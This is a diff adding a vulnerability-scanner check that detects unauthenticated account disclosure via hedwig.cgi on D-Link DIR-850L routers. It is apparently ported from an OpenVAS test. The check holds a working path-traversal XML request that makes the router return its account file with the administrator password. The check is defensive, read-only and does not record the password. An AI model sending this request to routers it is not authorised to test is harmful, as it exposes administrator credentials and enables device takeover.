@@ -1,0 +1,106 @@
+# D-Link DIR-850L < 1.14B07 BETA — unauthenticated account disclosure through hedwig.cgi (no CVE)
+#
+# hedwig.cgi of the DIR-850L web interface (also used by other DIR models) evaluates a "service" name taken from the
+# posted XML as a path, so DEVICE.ACCOUNT.xml of the getcfg directory is returned without a valid session. The reply
+# is the device account list, including the administrator password. The flaw was used by the Reaper IoT botnet.
+#
+# Detection (QoD 70): POST /hedwig.cgi with the NVT's XML (service ../../../htdocs/webinc/getcfg/DEVICE.ACCOUNT.xml,
+# cookie uid=<random>, Content-Type text/xml); the reply must hold <result>OK</result> and a <password>...</password>
+# element. Control: the same request for a service file that does not exist must NOT return that pair, so a server that
+# answers every request with the same canned account XML is not reported. The password value is never put in the
+# finding. Read-only.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_dlink_dir_850_mult_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: random session cookie, control request.
+uid: c24d7a12-e572-44f6-ac80-89fd16def83b
+name: "D-Link DIR-850L hedwig.cgi unauthenticated account disclosure"
+description: |
+  D-Link DIR-850L routers before 1.14B07 BETA return their account configuration, including the administrator
+  password, to an unauthenticated POST to /hedwig.cgi that names the DEVICE.ACCOUNT.xml configuration file.
+
+  The test posts the request with a random session cookie and reports the vulnerability when the reply carries a
+  successful result and a password element. A second request naming a file that does not exist must not produce the
+  same reply, so devices or proxies answering every request identically are not reported. The password is not
+  recorded.
+cves: []
+severity: critical
+category: exposure
+confidence_base: 0.30
+tags: [dlink, dir-850l, router, hedwig, credential-disclosure, reaper]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# References: OpenVAS/Greenbone NASL 2017/gb_dlink_dir_850_mult_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ uid: "nc" + rand_hex(5) }
+    store_as: q
+
+  - id: init-acct
+    action: set_var
+    var_name: acct
+    var_value: {status: 0, body: ""}
+
+  - id: acct
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/hedwig.cgi"
+    headers:
+      Cookie: "uid={{q.uid}}"
+      Content-Type: "text/xml"
+    body: "<?xml version=\"1.0\" encoding=\"utf-8\"?>\n<postxml>\n<module>\n<service>../../../htdocs/webinc/getcfg/DEVICE.ACCOUNT.xml</service>\n</module>\n</postxml>"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: acct
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(acct.body) == "string" { acct.body } else { "" };
+      #{ hit: acct.status == 200 && ereg("<result>OK</result>", b) && ereg("<password>.*</password>", b) }
+    store_as: res
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/hedwig.cgi"
+    headers:
+      Cookie: "uid={{q.uid}}"
+      Content-Type: "text/xml"
+    body: "<?xml version=\"1.0\" encoding=\"utf-8\"?>\n<postxml>\n<module>\n<service>../../../htdocs/webinc/getcfg/NOCTIS.NONE.xml</service>\n</module>\n</postxml>"
+    condition: "res.hit"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let cb = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      if res.hit && ctl.status > 0 && !ereg("<password>.*</password>", cb) { "DLINKHEDWIG" } else { "none" }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v
+    pattern: "^DLINKHEDWIG$"
+    on_match:
+      finding:
+        title: "D-Link DIR-850L hedwig.cgi unauthenticated account disclosure"
+        description: "hedwig.cgi returned the device account configuration, including a password element, to a request without a valid session, while a request for a file that does not exist did not, so an unauthenticated attacker can read the administrator credentials and take over the router."
+        remediation: "Update the DIR-850L firmware to 1.14B07 BETA or later (or replace the device if it is end of life), change the administrator password and never expose the web interface to untrusted networks."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "POST /hedwig.cgi naming getcfg/DEVICE.ACCOUNT.xml returned <result>OK</result> and a password element without authentication (value not recorded)"
